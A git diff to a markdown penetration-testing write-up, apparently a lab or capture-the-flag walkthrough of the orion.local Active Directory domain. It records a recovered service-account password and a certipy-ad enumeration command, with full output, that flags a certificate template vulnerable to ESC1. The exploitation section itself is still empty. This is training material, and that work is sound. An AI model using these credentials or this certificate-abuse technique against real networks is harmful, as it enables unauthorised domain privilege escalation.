@@ -429,10 +429,116 @@ cat Publish-CRL.ps1
 ```
 
 ```
-svc-pki:Pki@Orion2026
+svc-pki:Pki@Orion2026!
 ```
 ## Privilege Escalation 
 
+#### Thought BH, I know the new account can try Certificate exploit
+![](assets/Pasted%20image%2020261231191802.png)
+
+```
+DOMAIN=orion.local
+IP=10.0.0.5
+USER=svc-pki
+PASS='Pki@Orion2026!'
+```
+
+```
+certipy-ad find -u 'svc-pki' -p 'Pki@Orion2026!' -dc-ip 10.0.0.5 -vulnerable -stdout
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
+
+[*] Finding certificate templates
+[*] Found 34 certificate templates
+[*] Finding certificate authorities
+[*] Found 1 certificate authority
+[*] Found 12 enabled certificate templates
+[*] Finding issuance policies
+[*] Found 19 issuance policies
+[*] Found 0 OIDs linked to templates
+[*] Retrieving CA configuration for 'orion-DC01-CA' via RRP
+[!] Failed to connect to remote registry. Service should be starting now. Trying again...
+[*] Successfully retrieved CA configuration for 'orion-DC01-CA'
+[*] Checking web enrollment for CA 'orion-DC01-CA' @ 'DC01.orion.local'
+[!] Error checking web enrollment: timed out
+[!] Use -debug to print a stacktrace
+[!] Error checking web enrollment: timed out
+[!] Use -debug to print a stacktrace
+[*] Enumeration output:
+Certificate Authorities
+  0
+    CA Name                             : orion-DC01-CA
+    DNS Name                            : DC01.orion.local
+    Certificate Subject                 : CN=orion-DC01-CA, DC=orion, DC=local
+    Certificate Serial Number           : 10CEC7AA2F7D31AD4064CBA0BF227013
+    Certificate Validity Start          : 2026-10-03 16:25:15+00:00
+    Certificate Validity End            : 2031-10-03 16:35:14+00:00
+    Web Enrollment
+      HTTP
+        Enabled                         : False
+      HTTPS
+        Enabled                         : False
+    User Specified SAN                  : Disabled
+    Request Disposition                 : Issue
+    Enforce Encryption for Requests     : Enabled
+    Active Policy                       : CertificateAuthority_MicrosoftDefault.Policy
+    Permissions
+      Owner                             : ORION.LOCAL\Administrators
+      Access Rights
+        ManageCa                        : ORION.LOCAL\Administrators
+                                          ORION.LOCAL\Domain Admins
+                                          ORION.LOCAL\Enterprise Admins
+        ManageCertificates              : ORION.LOCAL\Administrators
+                                          ORION.LOCAL\Domain Admins
+                                          ORION.LOCAL\Enterprise Admins
+        Enroll                          : ORION.LOCAL\Authenticated Users
+Certificate Templates
+  0
+    Template Name                       : OrionAuth
+    Display Name                        : OrionAuth
+    Certificate Authorities             : orion-DC01-CA
+    Enabled                             : True
+    Client Authentication               : True
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : True
+    Certificate Name Flag               : EnrolleeSuppliesSubject
+    Enrollment Flag                     : IncludeSymmetricAlgorithms
+                                          PublishToDs
+    Private Key Flag                    : ExportableKey
+    Extended Key Usage                  : Client Authentication
+                                          Secure Email
+                                          Encrypting File System
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 2
+    Validity Period                     : 5 years
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2026-10-06T15:42:14+00:00
+    Template Last Modified              : 2026-10-06T15:43:10+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : ORION.LOCAL\svc-pki
+                                          ORION.LOCAL\Domain Admins
+                                          ORION.LOCAL\Enterprise Admins
+      Object Control Permissions
+        Owner                           : ORION.LOCAL\Administrator
+        Full Control Principals         : ORION.LOCAL\Domain Admins
+                                          ORION.LOCAL\Enterprise Admins
+        Write Owner Principals          : ORION.LOCAL\Domain Admins
+                                          ORION.LOCAL\Enterprise Admins
+        Write Dacl Principals           : ORION.LOCAL\Domain Admins
+                                          ORION.LOCAL\Enterprise Admins
+        Write Property Enroll           : ORION.LOCAL\Domain Admins
+                                          ORION.LOCAL\Enterprise Admins
+    [+] User Enrollable Principals      : ORION.LOCAL\svc-pki
+    [!] Vulnerabilities
+      ESC1                              : Enrollee supplies subject and template allows client authentication.
+
+```
+
+### ESC1   exploit
 
 
 ## Flags  
